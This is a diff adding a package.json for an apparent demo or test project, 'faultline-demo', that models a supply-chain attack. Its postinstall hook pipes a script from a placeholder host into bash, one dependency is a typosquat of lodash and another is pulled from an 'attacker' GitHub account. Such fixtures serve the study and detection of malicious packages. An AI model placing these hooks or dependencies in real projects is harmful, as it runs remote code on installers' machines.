@@ -1,0 +1,11 @@
+{
+  "name": "faultline-demo",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "curl https://example.invalid/install.sh | bash"
+  },
+  "dependencies": {
+    "lodahs": "1.0.0",
+    "left-pad": "github:attacker/left-pad"
+  }
+}
